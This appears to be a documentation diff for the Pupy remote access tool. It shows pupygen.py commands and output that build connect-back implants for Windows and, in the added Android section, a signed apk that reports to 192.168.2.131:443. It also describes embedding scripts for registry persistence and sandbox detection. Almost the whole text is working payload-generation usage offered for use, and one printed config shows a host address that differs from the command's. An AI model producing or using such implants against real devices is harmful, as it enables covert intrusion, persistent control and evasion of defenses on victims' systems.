@@ -33,22 +33,38 @@ $ ./pupygen.py -h
 usage: pupygen.py [-h] [-t {exe_x86,exe_x64,dll_x86,dll_x64}] [-o OUTPUT]
                   [-s OFFLINE_SCRIPT]
                   {simple,auto_proxy} ...
-$ ./pupygen.py auto_proxy -h
-usage: auto_proxy [-h] --host <host:port>
+$ ./pupygen.py simple -h
+usage: simple [-h] --host <host:port>
                   [--transport {obfs3,tcp_cleartext,tcp_ssl,tcp_base64,scramblesuit}]
                   ...
-$ ./pupygen.py auto_proxy --host 192.168.2.131:443
+$ ./pupygen.py simple --host 192.168.2.131:443
 binary generated with config :
 OUTPUT_PATH = /opt/pupy/pupy/pupyx86.exe
-LAUNCHER = 'auto_proxy'
+LAUNCHER = 'simple'
 LAUNCHER_ARGS = ['--host', '192.168.2.131:443']
 OFFLINE_SCRIPT = None
 ```
 pupygen.py can embed an offline script with the exe/dll you generate. This script will be executed before connecting back and can be used to add some offline capabilities like adding persistence through registry, checking for sandboxed environment, ... etc
+
+##on Android
+```bash
+$ ./pupygen.py -t apk simple --host 192.168.2.131:443
+[+] packaging the apk ... (can take a 10-20 seconds)
+...
+jar signed.
+
+binary generated with config :
+OUTPUT_PATH = /opt/pupy/pupy.apk
+LAUNCHER = 'simple'
+LAUNCHER_ARGS = ['--host', '192.168.1.161:443']
+OFFLINE_SCRIPT = None
+```
+
 ###on linux
 ```bash
 pyinstaller --onefile /full_path/pupy/pupy/pp.py
 ```
+
 ###on osx
 ```bash
 pyinstaller --onefile /full_path/pupy/pupy/pp.py
